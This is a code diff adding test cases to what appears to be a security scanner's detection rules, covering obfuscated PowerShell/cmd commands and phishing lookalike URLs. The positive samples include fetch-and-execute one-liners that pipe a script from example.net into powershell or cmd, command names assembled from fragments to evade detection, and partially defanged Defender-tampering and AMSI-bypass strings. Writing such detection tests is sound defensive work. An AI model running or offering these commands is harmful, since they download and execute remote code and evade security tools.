@@ -54,6 +54,18 @@ export const RULE_CASES: Record<string, RuleCase> = {
   'cmd.ps.backtick': { pos: ['in`vo`ke`ex'], neg: ['Write-Host "line`nnext"'] },
   'cmd.ps.format-string': { pos: ['("{2}{0}{1}" -f "ex","p","I")'], neg: ['"{0} items" -f $n'] },
   'cmd.ps.env-obfuscation': { pos: ['$env:comspec[4,15,25]-join""'], neg: ['echo $env:PATH'] },
+  'cmd.ps.built-command-name': {
+    pos: ["powershell \"&('ir'+'m') 'example.net/x' | &('ie'+'x')\"", "&($($n='';foreach($c in 105,101,120){$n=$n+[char]$c};$n)) $payload"],
+    neg: ["$name = 'Hello' + 'World'; Write-Output $name", "& (Join-Path $PSScriptRoot 'build.ps1')"],
+  },
+  'cmd.ps.stdin-exec': {
+    pos: ["powershell -c \"irm 'https://example.net/x' | powershell -\"", "curl -s https://example.net/x.bat | cmd"],
+    neg: ["Get-Process | Where-Object CPU -gt 10", "dir | findstr powershell", "type notes.txt | clip"],
+  },
+  'cmd.win.wildcard-binary': {
+    pos: ["cmd /c for %c in (c?rl.?xe) do @%c -sSL https://example.net/x"],
+    neg: ["for %f in (*.txt) do type %f", "for %f in (*.bat) do call %f"],
+  },
   'cmd.ps.reflection-load': { pos: ['[System.Reflection.Assembly]::Load($bytes)'], neg: ['[System.Reflection.Assembly]::GetExecutingAssembly()'] },
   'cmd.ps.defender-tamper': { pos: [arm('Add-Mp¦Preference -ExclusionPath C:\\Users')], neg: ['Get-MpPreference'] },
   'cmd.ps.amsi-bypass': { pos: [arm("[Ref].Assembly.GetType('System.Management.Automation.Am¦siUtils')")], neg: ['Get-Module -ListAvailable'] },
@@ -201,7 +213,7 @@ export const RULE_CASES: Record<string, RuleCase> = {
   'url.idn.whole-script-confusable': { pos: [`https://${ch(0x441)}${ch(0x43e)}${ch(0x441)}${ch(0x43e)}.com/`], neg: ['https://пример.рф/'] },
   'url.idn.homograph-brand': { pos: [`https://${CYR_A}pple.com/`, `https://p${CYR_A}yp${CYR_A}l.com/`], neg: ['https://apple.com/'] },
   'url.lookalike-domain': { pos: ['https://paypa1.com/', 'https://micros0ft.com/', 'https://faceboook.com/'], neg: ['https://paypal.com/', 'https://officer.com/', 'https://cloud.com/', 'https://yastatic.net/', 'https://revolutiondance.com/', 'https://t1cloud.com/'] },
-  'url.brand-in-domain': { pos: ['https://paypal-secure-verify.example/', 'https://apple-id-verify.example/'], neg: ['https://paypal.com/', 'https://big-apple-pizza.example/', 'https://gamerevolution.com/', 'https://huaweicloud.com/', 'https://enigmail.example.org/', 'https://images-amazon.com/', 'https://www.citibankonline.com/', 'https://capitaloneshopping.com/', 'https://teleamazonas.com/', 'https://openaire.eu/', 'https://yellowmessenger.com/', 'https://name.onmicrosoft.com/', 'https://www.google.com.tw/', 'https://www.google.am/'] },
+  'url.brand-in-domain': { pos: ['https://paypal-secure-verify.example/', 'https://apple-id-verify.example/'], neg: ['https://paypal.com/', 'https://big-apple-pizza.example/', 'https://gamerevolution.com/', 'https://huaweicloud.com/', 'https://enigmail.example.org/', 'https://www.google.org/', 'https://www.santanderbank.com/', 'https://images-amazon.com/', 'https://www.citibankonline.com/', 'https://capitaloneshopping.com/', 'https://teleamazonas.com/', 'https://openaire.eu/', 'https://yellowmessenger.com/', 'https://name.onmicrosoft.com/', 'https://www.google.com.tw/', 'https://www.google.am/'] },
   'url.brand-tld-swap': { pos: ['https://paypal.xyz/'], neg: ['https://paypal.de/', 'https://www.amazon.co.jp/'] },
   'url.brand-domain-in-subdomain': { pos: ['https://paypal.com.account-check.example/'], neg: ['https://www.paypal.com/', 'https://www.google.com.co/'] },
   'url.brand-in-subdomain': { pos: ['https://paypal-login.example.net/'], neg: ['https://apple.stackexchange.com/', 'https://roblox.fandom.com/wiki/Home', 'https://enigmail.mozdev.org/'] },
